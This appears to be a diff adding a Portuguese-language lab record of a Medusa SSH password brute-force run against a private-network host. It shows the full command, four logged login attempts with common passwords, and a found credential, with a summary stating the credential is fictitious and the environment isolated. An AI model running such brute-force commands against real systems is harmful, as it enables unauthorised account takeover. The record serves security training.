@@ -1,0 +1,14 @@
+Comando:
+medusa -h 192.168.50.10 -u aluno_lab -P ~/medusa-lab/senhas-lab.txt -M ssh -n 22 -t 1 -f -O ~/medusa-lab/resultado-medusa.txt
+
+Tentativas registradas:
+2026-12-19 09:20:56 ACCOUNT CHECK: [ssh] Host: 192.168.50.10 User: aluno_lab Password: 123456
+2026-12-19 09:20:59 ACCOUNT CHECK: [ssh] Host: 192.168.50.10 User: aluno_lab Password: senha123
+2026-12-19 09:21:03 ACCOUNT CHECK: [ssh] Host: 192.168.50.10 User: aluno_lab Password: admin123
+2026-12-19 09:21:03 ACCOUNT CHECK: [ssh] Host: 192.168.50.10 User: aluno_lab Password: lab123
+2026-12-19 09:21:03 ACCOUNT FOUND: [ssh] Host: 192.168.50.10 User: aluno_lab Password: lab123 [SUCCESS]
+
+Resumo:
+- Credencial fictícia encontrada na quarta tentativa.
+- Tempo aproximado entre a primeira tentativa registrada e o sucesso: sete segundos.
+- Ambiente isolado, sem alvo real.
